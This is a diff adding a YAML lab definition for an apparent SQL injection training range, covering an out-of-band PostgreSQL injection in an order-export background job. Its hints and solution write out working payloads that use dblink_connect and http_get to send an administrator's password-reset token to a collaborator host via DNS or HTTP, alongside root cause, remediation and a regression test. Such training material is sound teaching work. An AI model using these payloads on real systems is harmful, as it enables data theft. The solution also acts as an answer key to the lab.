@@ -1,0 +1,82 @@
+# OOB-02 — Order export: exfiltrate over DNS or HTTP
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: OOB-02
+order: 18
+title: 'Order export: exfiltrate over DNS or HTTP'
+category: oob
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: Carry a secret to the collaborator inside a host name or URL.
+scenario: The same export job as OOB-01. This time, bring something back.
+objective: Deliver the administrator's pending password-reset token to the collaborator, as part of a DNS name or
+  HTTP request for <code>{collab}</code>.
+application:
+  feature: orders.export
+  feature_name: E-mailed order history export (background job)
+  route: POST /account/orders/export
+  parameter: from_date (form field)
+  query_context: String literal in an asynchronous background job
+  verbose_errors: false
+completion:
+  validator: oast_secret
+  condition: The collaborator logged an interaction for this lab whose host name, path, query or login fields contained
+    the token.
+  evidence: The academy polls the local collaborator for an interaction that carries the reset token.
+prerequisites:
+- OOB-01.
+learning_objectives:
+- Concatenate query results into a host name.
+- Use the <code>http</code> extension (<code>http_get</code>) for HTTP callbacks where it is installed.
+accounts:
+- username: casey.morgan
+  password: NexaShop!24
+  role: Customer
+  you: true
+hints:
+- Build the host name with <code>||</code>.
+- <code>'host=' || (SELECT token FROM …) || '.{collab} user=a password=a dbname=a'</code>
+solution:
+  walkthrough:
+  - text: 'Submit this as the start date:'
+    code: 2024-01-01'; SELECT dblink_connect('host='||(SELECT token FROM password_resets WHERE user_id=1 AND used_at
+      IS NULL LIMIT 1)||'.{collab} user=a password=a dbname=a')--
+  - text: 'With the HTTP extension available you can use HTTP instead:'
+    code: 2024-01-01'; SELECT status FROM http_get('http://{collab}/?t='||(SELECT token FROM password_resets WHERE
+      user_id=1 AND used_at IS NULL LIMIT 1))--
+  - text: The collaborator log shows the token as the extracted value. Solved.
+source_to_sink:
+- 'Source: from_date (form field) — sent to POST /account/orders/export.'
+- 'Feature: E-mailed order history export (background job).'
+- While this lab runs in vulnerable mode the shop dispatches to export_exfiltrate(); otherwise the parameterised
+  export_rows() runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in an asynchronous background job) and executed
+  by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: The collaborator logged an interaction for this lab whose host name, path, query or login fields contained
+  the token.'
+root_cause: The application builds its SQL statement by inserting from_date directly into the query text, so quotes,
+  comments and keywords in the input change the statement's structure instead of being treated as data. The query
+  runs in a background job, so neither results, errors nor timing reach you; the database's dblink extension can
+  still open outbound connections.
+remediation: 'The secure version parses the date and binds it; in production, extensions such as dblink should not
+  be available to the application''s database account. Keep the SQL text fixed and pass every value as a driver
+  parameter (%s placeholders), as export_rows() does. Defence in depth: a least-privilege database account per application,
+  statement timeouts and generic error pages.'
+engine_notes: A DNS label holds at most 63 characters, so long values must be split. If the PostgreSQL image was
+  built with the optional <code>pgsql-http</code> extension, <code>http_get(url)</code> sends an HTTP request instead
+  (check the Environment page).
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out and this lab's collaborator interactions
+    are cleared. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-OOB-02
+  vulnerable: nexamart.storefront.vulnerable.orders.export_exfiltrate
+  secure: nexamart.storefront.repositories.orders.export_rows
+regression_test: tests/test_labs.py::x_oob02
